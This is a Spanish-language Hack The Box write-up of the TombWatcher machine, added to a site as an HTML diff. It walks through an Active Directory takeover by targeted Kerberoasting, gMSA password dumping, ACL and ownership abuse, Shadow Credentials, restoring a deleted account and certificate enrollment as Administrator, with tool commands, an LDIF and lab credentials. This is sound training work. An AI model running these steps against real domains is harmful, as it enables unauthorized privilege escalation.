@@ -1,0 +1,201 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>TombWatcher - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="TombWatcher, a medium Hack The Box machine: targeted Kerberoasting, a gMSA dump, and inheriting GenericAll over an OU to reach Administrator.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">TombWatcher</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-08-22">agosto 22, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>21 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">Kerberoasting</span>
+                <span class="writeup-tag">gMSA</span>
+                <span class="writeup-tag">ADCS</span>
+                <span class="writeup-tag">Shadow Credentials</span>
+                <span class="writeup-tag">OU Abuse</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/tombwatcher/tombwatcher.png" alt="TombWatcher" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconocimiento</h2>
+<p>TombWatcher es un controlador de dominio, y empezamos con <code>henry</code> / <code>H3nry_987TGV!</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/01.png" alt="» nmap -p53,80,88,135,139,389,445,464,593,636,3268,3269,5985,9389 -sCV -oN targetted 10.10" width="1367" height="763" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/02.png" alt="3269/tcp open ssl/ldap Microsoft Windows Active Directory LDAP (Domain: tombwatcher.htb@.," width="1381" height="282" loading="lazy" decoding="async"></figure>
+<p>Reconocimiento estándar de AD: SMB, el servidor web del 80 (IIS) y sus directorios:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/03.png" alt="SMB 10.10.11.72 445 DCO1 *1 Windows 10 / Server 2019 Build 17763 x64 (name:DC@1) (domain:" width="1702" height="177" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/04.png" alt="http://10.10.11.72/ 200 0K CountryRESERVEDZZ, HTTPServerMicrosoft-I15/10.8, IP10." width="1832" height="398" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/05.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1508" height="835" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/06.png" alt="gobuster dir -u http://10.10.11.72/ -w /usr/share/SecLists/Discovery/Web-Content/directo" width="1453" height="343" loading="lazy" decoding="async"></figure>
+<p>Los shares se leen, pero NETLOGON y el resto no tienen nada útil:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/07.png" alt=") smbmap -H 10.10.11.72 -u henry -p &#x27;H3nry_987TGV!&#x27;" width="1103" height="291" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/08.png" alt="smbclient \\\\10.10.11.72\\IPC$ --user tombwatcher.htb/henry%&#x27;H3nry_987TGV!&#x27;" width="920" height="135" loading="lazy" decoding="async"></figure>
+<p>La enumeración de usuarios nos da la lista. No hay objetivos AS-REP ni Kerberoast de salida:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/09.png" alt="*1 Windows 10 / Server 2019 Build 17763 x64 (name:DC@1) (domain:tombwatcher.htb) (signin" width="1802" height="402" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/10.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12: UserWar" width="1027" height="434" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/11.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12: User" width="916" height="366" loading="lazy" decoding="async"></figure>
+
+<h2 id="spn">Escribiendo un SPN para roastear a Alfred</h2>
+<p>BloodHound muestra el primer movimiento: henry puede escribir un SPN en <code>Alfred</code>, lo que lo convierte en cuenta Kerberoasteable:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/12.png" alt="@) E~lordvortex/Acadenia/maquinas/maquina/content/bloodhound  6 « bloodhound-python -c a" width="1772" height="194" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/13.png" alt="C) ALFRED@TOMBWATCHER HTB" width="958" height="292" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/14.png" alt="WiteSPN ° Addself ReadGMSAPassword" width="1140" height="196" loading="lazy" decoding="async"></figure>
+<p><code>targetedKerberoast</code> automatiza justo eso: encuentra cuentas donde podemos poner un SPN y pide el ticket:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/15.png" alt="89  Mm Herramientas WM Clases WM Cursos WM Bugbounty WM EPT WM OSINT WM Vulnerabilities" width="1349" height="743" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/16.png" alt="python targetedKerberoast.py -v -d &#x27;tombwatcher.htb&#x27; -u &#x27;henry&#x27; -p &#x27;H3nry 987TGV!&#x27;" width="1908" height="390" loading="lazy" decoding="async"></figure>
+<p>El ticket crackea, y la contraseña de Alfred es <code>basketball</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/17.png" alt="OpenCL API (OpenCL 3.0 PoCL 3.1+debian Linux, None+Asserts, RELOC, SPIR, LLVM 15.0.6, SLEE" width="1543" height="408" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/18.png" alt="$krb5tgs$23$*A1fred$TOMBWATCHER . HTB$tombwatcher . htb/Alfred*$c1238eda5cc5c113642b1680af" width="1919" height="429" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/19.png" alt="SMB 10.10.11.72 445 DCO1 *1 Windows 10 / Server 2019 Build 17763 x64 (name:DC@1) (domain" width="1698" height="139" loading="lazy" decoding="async"></figure>
+
+<h2 id="infra">Entrando en Infrastructure</h2>
+<p>Alfred tiene <strong>AddSelf</strong> sobre el grupo Infrastructure. SAMR ignora ese derecho, así que <code>net rpc group addmem</code> falla:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/20.png" alt="Addself" width="689" height="176" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/21.png" alt="net rpc group addmem Infrastructure Alfred -U TOMBWATCHER/Alfred%basketball -S 10.10" width="1059" height="135" loading="lazy" decoding="async"></figure>
+<p>LDAP sí lo respeta. Primero buscamos los DN exactos, porque hay dos objetos con nombres parecidos y confundir CN con OU rompe la petición:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/22.png" alt="ldapsearch -x -H ldap://10.10.11.72 -D &#x27;TOMBWATCHER\Alfred&#x27; -w &#x27;basketball&#x27; -b DC=tombw" width="1448" height="322" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/23.png" alt="ldapsearch -x -H ldap://10.10.11.72 -D &#x27;TOMBWATCHER\Alfred&#x27;" width="979" height="400" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/24.png" alt="-b DC=tombwatcher,DC=htb (distinguishedName=CN=Infrastructure,CN=Users,DC=tombwatcher,D" width="1088" height="385" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/25.png" alt="# refldap://ForestDnsZones . tombwatcher.htb/DC=ForestDnsZones,DC=tombwatcher,DC=" width="953" height="364" loading="lazy" decoding="async"></figure>
+<p>Luego nos añadimos con <code>ldapmodify</code> y un LDIF:</p>
+<pre data-language="ldif"><code>dn: CN=Infrastructure,CN=Users,DC=tombwatcher,DC=htb
+changetype: modify
+add: member
+member: CN=Alfred,CN=Users,DC=tombwatcher,DC=htb</code></pre>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/26.png" alt="ldapmodify -x -H ldap://10.10.11.72:389 -D &#x27;tombwatcher\Alfred&#x27; -w &#x27;basketball&#x27; -f addse" width="1071" height="190" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/27.png" alt="net rpc group members Infrastructure -U TOMBWATCHER/Alfred%basketball -S 10.10.11.72" width="1035" height="168" loading="lazy" decoding="async"></figure>
+
+<h2 id="gmsa">ReadGMSAPassword</h2>
+<p>Los miembros de Infrastructure pueden leer la contraseña de la gMSA, que es el objetivo del grupo:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/28.png" alt="INFRASTRUCTURE@TOMBWATCHER HTB ANSIBLE_DEVS@TOMBWATCHER HTB" width="999" height="254" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/29.png" alt="Todo Imigenes Videos Videoscortos Noticas Maps Libros  Mas ~ Her" width="794" height="279" loading="lazy" decoding="async"></figure>
+<p>gMSADumper extrae el hash de <code>ansible_dev$</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/30.png" alt="which is granted the abiliy to retrieve the GMSA&#x27;s password, simply steal the token from" width="634" height="393" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/31.png" alt="ansible_dev$:aes256-cts-hmac-shal-96:dae98d218c6a20033dd7elc6bcf37cde9a7c04ad1cfada89091bf" width="1152" height="291" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/32.png" alt="SMB 10.10.11.72 445 DCO1 *1 Windows 10 / Server 2019 Build 17763 x64 (name:DC@1) (domain" width="1692" height="181" loading="lazy" decoding="async"></figure>
+<p>Esa cuenta de máquina puede forzar un cambio de contraseña de <code>sam</code>, así que la reseteamos con bloodyAD:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/33.png" alt="ANSIBLE_DEVS@TOMBWATCHER HTB SAM@TOMBWATCHER HTB" width="961" height="190" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/34.png" alt="python bloodyAD.py --host 10.10.11.72 -d tombwacther.htb -u &#x27;ansible_dev$&#x27; -p :ecbh4146b" width="1708" height="260" loading="lazy" decoding="async"></figure>
+
+<h2 id="john">De sam a john</h2>
+<p>sam tiene <strong>WriteOwner</strong> sobre john. Tomamos la propiedad, nos damos FullControl y luego sacamos el hash de john con Shadow Credentials:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/35.png" alt="SAM@TOMBWATCHER HTB JOHN@TOMBWATCHER HTB" width="954" height="246" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/36.png" alt=") owneredit.py -action write -new-owner sam -target john tombwacther.htb/sam:&#x27;NewPassword1" width="1214" height="98" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/37.png" alt="* - distinguishedName: CN=Domain Admins,CN=Users,DC=tombwatcher,DC=htb" width="893" height="243" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/38.png" alt="» dacledit.py -action &#x27;write&#x27; -rights &#x27;FullControl&#x27; -principal &#x27;sam&#x27; -target-dn &#x27;CN=JOHN,C" width="1870" height="92" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/39.png" alt="certipy shadow auto -dc-ip 10.10.11.72 -target-ip 10.10.11.72 -u sam@tombwatcher.htb -ac" width="1340" height="549" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/40.png" alt="python targetedKerberoast.py -v -d &#x27;tombwatcher.htb&#x27; -u sam -p &#x27;NewPassword123!&#x27;" width="1905" height="430" loading="lazy" decoding="async"></figure>
+<p>El hash de john es válido por WinRM:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/41.png" alt="SMB 10.10.11.72 445 DCO1 *1 Windows 10 / Server 2019 Build 17763 x64 (name:DCO1) (domain" width="1722" height="191" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/42.png" alt="Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplaye:" width="854" height="316" loading="lazy" decoding="async"></figure>
+
+<h2 id="ou">GenericAll sobre la OU de ADCS</h2>
+<p>Como john tenemos <strong>GenericAll</strong> sobre la unidad organizativa ADCS. Eso significa que cualquier ACE que añadamos ahí se hereda a todos los objetos de dentro:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/43.png" alt="JOHN@TOMBWATCHER HTB DCS@TOMBWATCHER HTE" width="606" height="234" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/44.png" alt="With full control of the OU, you may add a new ACE on the OU that willinherit down to the" width="622" height="139" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/45.png" alt="GenericAll ACE on the OU that willinherit down to all object types. Again, this can be don" width="566" height="228" loading="lazy" decoding="async"></figure>
+<p>Primero necesitamos el distinguished name de la OU:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/46.png" alt="objectcategory : CN=Organizational-Unit,CN=Schema,CN=Configuration,DC=tombwatcher,DC=htb" width="1335" height="470" loading="lazy" decoding="async"></figure>
+<p>La OU parece vacía, algo raro para una CA. Mirando objetos eliminados aparece <code>cert_admin</code>, la cuenta que debería vivir ahí:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/47.png" alt="*Evil-WinRM* PS C:\inetpub cd wwwroot" width="790" height="914" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/48.png" alt="PowerShell 5.1.17763.1 available" width="436" height="99" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/49.png" alt="*Evil-WinRM* PS C:\Users\john\Documents Get-ADObject -Filter &#x27;isDeleted -eq $true -and ob" width="1437" height="652" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/50.png" alt="*Evil-WinRM* PS C:\Users\john\Documents Restore-ADObject -Identity CN=cert_admin\OADEL:c" width="1823" height="665" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/51.png" alt="*Evil-WinRM* PS C:\Users\john\Documents Get-ADUser -Filter * -SearchBase OU=ADCS,DC=tomb" width="1441" height="910" loading="lazy" decoding="async"></figure>
+<p>Mapeamos los GUIDs del esquema y obtenemos la OU por su ObjectGUID, porque eso es lo que necesita el ACE:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/52.png" alt="*Evil-WinRM* PS C:\Temp $ACE = New-ADObjectAccessControlEntry -Verbose -Principalldentity" width="1877" height="178" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/53.png" alt="*Evil-WinRM* PS C:\Temp $0U = Get-DomainOU -Raw (BE54CC4B-F7F3-4069-9085-18D905FF7A31)" width="956" height="91" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/54.png" alt="Database Info Node Info Analysis" width="551" height="285" loading="lazy" decoding="async"></figure>
+<p>Restauramos cert_admin en la OU y confirmamos los objetos que hay dentro:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/55.png" alt="*Evil-WinRM*" width="990" height="175" loading="lazy" decoding="async"></figure>
+<p>Ahora añadimos un ACE GenericAll para john sobre la OU, para que se herede a cert_admin:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/56.png" alt="certipy shadow auto -dc-ip 10.10.11.72 -target-ip 10.10.11.72 -u john@tombwatcher -accou" width="1514" height="519" loading="lazy" decoding="async"></figure>
+<p>Con ese derecho heredado podemos hacer Shadow Credentials contra cert_admin y recuperar su hash:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/57.png" alt="SMB 10.10.11.72 445 DCO1 *1 Windows 10 / Server 2019 Build 17763 x64 (name:DCO1) (domain" width="1691" height="172" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/58.png" alt="certipy find -dc-ip 10.10.11.72 -target-ip 10.10.11.72 -u cert_admin -hashes f87ebf@febd" width="1301" height="514" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/59.png" alt=") cat 20250823022457 Certipy.txt" width="1108" height="816" loading="lazy" decoding="async"></figure>
+<p>cert_admin se borra repetidamente, así que ten a mano el comando de restauración:</p>
+<pre data-language="powershell"><code>Restore-ADObject -Identity "CN=cert_admin\0ADEL:c1f1f0fe-df9c-494c-bf05-0679e181b358,CN=Deleted Objects,DC=tombwatcher,DC=htb"</code></pre>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/60.png" alt="OHN@TOMBWATCHER HTH" width="427" height="405" loading="lazy" decoding="async"></figure>
+
+<h2 id="adcs">Enumeración de certificados</h2>
+<p>Con cert_admin enumeramos AD CS. Las primeras pasadas muestran las plantillas habituales y algunas observaciones (ESC2/ESC3 en la plantilla User) que no son explotables por sí solas:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/61.png" alt="Certificate Authorities" width="975" height="896" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/62.png" alt="+ User Enrollable Principals" width="1910" height="242" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/63.png" alt="Certificate Authorities" width="907" height="910" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/64.png" alt="+ User Enrollable Principals" width="1900" height="269" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/65.png" alt="= * Remarks ESC2 Target Template and ESC3 Target Template , often because Schema Version" width="1210" height="154" loading="lazy" decoding="async"></figure>
+<p>Ejecutando certipy otra vez como john, ahora que la herencia de la OU le da derechos sobre cert_admin, aparece la plantilla interesante:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/66.png" alt="python bloodyAD.py --host &#x27;10.10.11.72&#x27; -d &#x27;tombwatcher.htb&#x27; -u &#x27;john&#x27; -p :ad9324754583e" width="1498" height="583" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/67.png" alt="*Evil-WinRM* PS C:\Users\john\Documents Get-ADObject -Filter &#x27;isDeleted -eq $true -and ob" width="1437" height="652" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/68.png" alt="*Evil-WinRM* PS C:\Temp Set-ADAccountPassword -Identity cert_admin -Reset -NewPassword (C" width="1512" height="166" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/69.png" alt="Certificate Authorities" width="1722" height="960" loading="lazy" decoding="async"></figure>
+<p>Pedimos un certificado para Administrator y nos autenticamos con él:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/70.png" alt="-dc-ip &#x27;10.10.11.72&#x27; -target &#x27;DCO1.tombwatcher.htb&#x27; \" width="862" height="350" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/71.png" alt="-pfx &#x27;cert_admin.pfx&#x27; -on-behalf-of &#x27;tombwatcher\Administrator" width="859" height="401" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/72.png" alt="* Security Extension SID: &#x27;S-1-5-21-1392491010-1358638721-2126982587-500" width="1248" height="404" loading="lazy" decoding="async"></figure>
+<p>El hash de Administrator, y shell:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/tombwatcher/73.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1034" height="298" loading="lazy" decoding="async"></figure>
+
+<h2 id="why">Por qué la herencia de la OU es la clave</h2>
+<p>En AD las ACLs no solo se aplican a un objeto: los ACE de un contenedor se heredan a sus hijos. GenericAll sobre una OU equivale, por tanto, a GenericAll sobre cada objeto que esté o llegue a estar dentro. cert_admin estaba borrado precisamente para esconderlo, pero restaurarlo en la OU hizo que el derecho heredado se aplicara, y esa cuenta es la que tiene derechos sobre las plantillas de certificado.</p>
+
+        </div>
+  </article>
+</body>
+</html>
